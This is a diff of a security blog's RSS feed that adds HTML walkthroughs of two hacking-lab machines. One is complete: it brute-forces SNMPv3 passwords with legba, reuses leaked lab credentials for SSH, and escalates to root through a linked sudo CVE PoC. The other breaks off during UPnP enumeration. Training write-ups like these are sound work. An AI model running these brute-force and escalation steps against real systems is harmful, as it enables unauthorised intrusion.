@@ -1,126 +1,435 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Information-Disclosure on Null Blog</title>
     <link>https://nvru.github.io/tags/information-disclosure/</link>
     <description>Recent content in Information-Disclosure on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sun, 16 Aug 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/information-disclosure/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sun, 16 Aug 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/information-disclosure/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Sysadmins - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/sysadmins/</link>
       <pubDate>Sun, 16 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/sysadmins/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.82.76&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.1.142.188&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan-tcp&#34;&gt;RustScan TCP&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.1.142.188 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     vsftpd 3.0.5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    nginx 1.24.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;nmap-udp&#34;&gt;Nmap UDP&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap --top-ports &lt;span style=&#34;color:#ae81ff&#34;&gt;100&lt;/span&gt; -sU 10.1.142.188
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h5 id=&#34;result&#34;&gt;Result&lt;/h5&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;161/udp  open  snmp    net-snmp SNMPv3
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed the following services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Sysadmins machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.82.76</code></li>
+<li><strong>Target IP:</strong> <code>10.1.142.188</code></li>
+</ul>
+<p>The objective was to enumerate the target, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan-tcp">RustScan TCP</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.142.188 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>21/tcp   open  ftp     vsftpd 3.0.5
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    nginx 1.24.0
+</span></span></code></pre></div><h4 id="nmap-udp">Nmap UDP</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap --top-ports <span style="color:#ae81ff">100</span> -sU 10.1.142.188
+</span></span></code></pre></div><h5 id="result">Result</h5>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>161/udp  open  snmp    net-snmp SNMPv3
+</span></span></code></pre></div><p>The scan revealed the following services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>21</td>
+					<td>FTP</td>
+					<td>vsftpd 3.0.5</td>
+			</tr>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>nginx 1.24.0</td>
+			</tr>
+			<tr>
+					<td>161/udp</td>
+					<td>SNMP</td>
+					<td>net-snmp SNMPv3</td>
+			</tr>
+	</tbody>
+</table>
+<p>I started by enumerating the anonymous FTP service.</p>
+<hr>
+<h3 id="ftp-enumeration">FTP Enumeration</h3>
+<p>Anonymous login was enabled and contained a single file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget ftp://10.1.142.188/data_breach_notification.txt
+</span></span></code></pre></div><p>The downloaded file was a notification informing users that a recent breach had leaked passwords and referenced a Pastebin page containing the compromised credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>https://pastebin.com/mqPMU1cF
+</span></span></code></pre></div><p>I downloaded the leaked password list.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget https://pastebin.com/raw/mqPMU1cF -O compromised_password
+</span></span></code></pre></div><p>The file only contained passwords, so I continued gathering usernames before attempting any authentication attacks.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing the web application showed a company website for system administration services.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hsm/sysadmins/http.png"></p>
+<p>While browsing the site I identified the internal domain name.</p>
+<p><img alt="Domain" loading="lazy" src="/images/hsm/sysadmins/domain.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>sysadmins.hsm
+</span></span></code></pre></div><p>The contact page did not expose any obvious vulnerabilities.</p>
+<p><img alt="Contact Page" loading="lazy" src="/images/hsm/sysadmins/contact_page.png"></p>
+<p>Continuing enumeration revealed the company team members.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby
+</span></span><span style="display:flex;"><span>helena
+</span></span><span style="display:flex;"><span>peter
+</span></span></code></pre></div><p><img alt="Team Page" loading="lazy" src="/images/hsm/sysadmins/team_page.png"></p>
+<p>With a list of usernames and leaked passwords, SNMP became the most interesting target.</p>
+<hr>
+<h3 id="snmp-enumeration">SNMP Enumeration</h3>
+<p>The service was running <strong>SNMPv3</strong>, which limited the available brute-force tools.</p>
+<p>I initially tested <code>snmpwn</code>, which successfully identified a valid username.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby
+</span></span></code></pre></div><p><img alt="Valid User" loading="lazy" src="/images/hsm/sysadmins/found_user.png"></p>
+<p>Since the tool was unreliable, I switched to <strong>legba</strong> to perform a password-only attack.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./legba snmp3 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --target 10.1.142.188 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --username waserby <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --password compromised_password
+</span></span></code></pre></div><p>The attack successfully recovered the SNMP password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby:butterfly
+</span></span></code></pre></div><p><img alt="Bruteforce" loading="lazy" src="/images/hsm/sysadmins/brute_snmp.png"></p>
+<p>Using the recovered credentials with <code>snmpwalk</code> exposed additional information.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>snmpwalk -v3 -u waserby -A butterfly -l authNoPriv 10.1.142.188
+</span></span></code></pre></div><p><img alt="SNMPWalk" loading="lazy" src="/images/hsm/sysadmins/snmpwalk_cmd.png"></p>
+<p>The SNMP data disclosed SSH credentials for <strong>helena</strong>.</p>
+<p><img alt="SSH Credentials" loading="lazy" src="/images/hsm/sysadmins/helena_creds.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh helena@sysadmins.hsm
+</span></span></code></pre></div><p>Password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PerfectIsTheEnemyOfDone223!
+</span></span></code></pre></div><p><img alt="SSH Access" loading="lazy" src="/images/hsm/sysadmins/ssh_helena.png"></p>
+<p>Initial access was successfully obtained as <strong>helena</strong>.</p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<p>After obtaining a shell I performed basic local enumeration.</p>
+<h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="Sudo" loading="lazy" src="/images/hsm/sysadmins/sudo_helena.png"></p>
+<p>No immediately useful sudo permissions were available.</p>
+<p>Only one normal user existed on the system.</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/sysadmins/only_helena.png"></p>
+<p>No interesting SUID binaries were present.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="SUID" loading="lazy" src="/images/hsm/sysadmins/no_suid.png"></p>
+<p>No exploitable Linux capabilities were found.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Capabilities" loading="lazy" src="/images/hsm/sysadmins/no_cap.png"></p>
+<p>Since <code>curl</code> was installed, I transferred <strong>LinPEAS</strong> to the target for further enumeration.</p>
+<p><img alt="curl" loading="lazy" src="/images/hsm/sysadmins/curl_exist.png"></p>
+<p>LinPEAS reported the installed version of <strong>sudo</strong> as vulnerable to <strong>CVE-2025-32463</strong>.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Searching for a proof of concept led me to the following repository:</p>
+<ul>
+<li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot">https://github.com/pr0v3rbs/CVE-2025-32463_chwoot</a></li>
+</ul>
+<p><img alt="PoC" loading="lazy" src="/images/hsm/sysadmins/google_cve.png"></p>
+<p>Running the exploit successfully resulted in a root shell.</p>
+<p><img alt="Root" loading="lazy" src="/images/hsm/sysadmins/root.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SNMP
+</span></span><span style="display:flex;"><span>waserby:butterfly
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH
+</span></span><span style="display:flex;"><span>helena:PerfectIsTheEnemyOfDone223!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>f47e15d6b346cb443b77f71fb2b2d946
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>2c0ae869620220c3ee66afb9c91e9ed7
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Anonymous FTP
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Password Leak)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Web Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Username Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SNMPv3 Password Bruteforce
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (SSH Credentials)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Local Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Vulnerable sudo (CVE-2025-32463)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/peass-ng/PEASS-ng/tree/master/linPEAS">PEASS-ng – LinPEAS</a></li>
+<li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot">CVE-2025-32463 Proof of Concept (chwoot)</a></li>
+<li><a href="https://github.com/evilsocket/legba">Legba</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Rooted - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/rooted/</link>
       <pubDate>Wed, 12 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/rooted/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.6&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access using credentials disclosed by the UPnP service, and escalate privileges by abusing a SUID &lt;code&gt;cpulimit&lt;/code&gt; binary.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/rooted/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.6 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8888/tcp open  upnp    syn-ack MiniUPnP 2.3.9 (UPnP 1.1)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| fingerprint-strings:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   FourOhFourRequest, GetRequest:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     HTTP/1.0 404 Not Found
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 134
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   GenericLines:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   HTTPOptions:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     HTTP/1.0 501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   RTSPRequest:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     RTSP/1.0 501 Not Implemented
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Type: text/html
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Connection: close
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Content-Length: 149
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Rooted machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.6</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access using credentials disclosed by the UPnP service, and escalate privileges by abusing a SUID <code>cpulimit</code> binary.</p>
+<p><img alt="Machine Information" loading="lazy" src="/images/hmv/rooted/vm.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.6 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     syn-ack OpenSSH 10.0p2 Debian 7+deb13u2 (protocol 2.0)
+</span></span><span style="display:flex;"><span>8888/tcp open  upnp    syn-ack MiniUPnP 2.3.9 (UPnP 1.1)
+</span></span><span style="display:flex;"><span>| fingerprint-strings:
+</span></span><span style="display:flex;"><span>|   FourOhFourRequest, GetRequest:
+</span></span><span style="display:flex;"><span>|     HTTP/1.0 404 Not Found
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 134
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   GenericLines:
+</span></span><span style="display:flex;"><span>|     501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   HTTPOptions:
+</span></span><span style="display:flex;"><span>|     HTTP/1.0 501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span><span style="display:flex;"><span>|   RTSPRequest:
+</span></span><span style="display:flex;"><span>|     RTSP/1.0 501 Not Implemented
+</span></span><span style="display:flex;"><span>|     Content-Type: text/html
+</span></span><span style="display:flex;"><span>|     Connection: close
+</span></span><span style="display:flex;"><span>|     Content-Length: 149
+</span></span><span style="display:flex;"><span>|     Server: Debian/6.12.74+deb13+1-amd64 UPnP/1.1 MiniUPnPd/2.3.9
+</span></span></code></pre></div><p>The scan revealed two exposed services:</p>
+<ul>
+<li>SSH on port <code>22</code></li>
+<li>UPnP on port <code>8888</code></li>
+</ul>
+<p>Since the UPnP service was less common, I started by enumerating it.</p>
+<hr>
+<h3 id="upnp-enumeration">UPnP Enumeration</h3>
+<p>After some research, I found that the MiniUPnP service exposes a <code>rootDesc.xml</code> file.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://www.rapid7.com/blog/post/2020/12/22/upnp-with-a-holiday-cheer/">https://www.rapid7.com/blog/post/2020/12/22/upnp-with-a-holiday-cheer/</a></li>
+</ul>
+<p>I retrieved the XML file with:</p>
